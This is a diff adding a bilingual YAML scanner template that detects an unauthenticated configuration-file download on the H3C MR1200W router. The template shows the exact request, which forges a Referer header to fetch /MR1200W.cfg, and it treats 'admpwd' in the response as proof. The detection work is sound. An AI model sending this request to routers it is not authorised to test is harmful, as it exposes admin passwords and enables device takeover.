@@ -1,0 +1,65 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv-h3c-mr1200w-cfg-leak
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /MR1200W.cfg
+    Headers: 'Referer: http://{{Host}}/userLogin.asp'
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 伪造管理界面 Referer 直接下载路由器配置文件
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: admpwd
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 90
+Author: TestSecScan
+CweId: CWE-284
+CvssScore: '8.2'
+Fingerprint: H3C
+Lang:
+  - all
+Tags:
+  - info-leak
+  - unauth
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: H3C MR1200W 路由器配置文件未授权下载
+    Description: |
+      H3C MR1200W 家用路由器的 Web 服务对 /MR1200W.cfg 校验不全：携带
+      Referer: http://<host>/userLogin.asp 即可在未登录状态下下载完整配置文件，
+      其中包含 admpwd（管理员密码）等敏感字段。
+      判定依据（**强特征**）：响应体包含配置文件的 admpwd 字段；普通 404/错误页不会包含。
+      已知边界：仅影响 MR1200W 型号（其它型号配置文件名不同，未覆盖）；若固件已修复则
+      返回 302/404 不命中。
+    Solution: |
+      及时升级固件；在管理口/防火墙上限制路由器 Web 管理界面的访问来源。
+  en:
+    Name: H3C MR1200W Router Configuration File Unauthorized Download
+    Description: |
+      The H3C MR1200W home router web service insufficiently validates /MR1200W.cfg:
+      sending Referer: http://<host>/userLogin.asp downloads the full configuration
+      unauthenticated, including admpwd (admin password) and other sensitive fields.
+      Detection (strong evidence): response body contains the admpwd field; normal
+      404/error pages do not.
+      Known limits: only the MR1200W model (other models use different cfg names); fixed
+      firmware returns 302/404 and does not match.
+    Solution: |
+      Upgrade firmware promptly; restrict access to the router management interface.
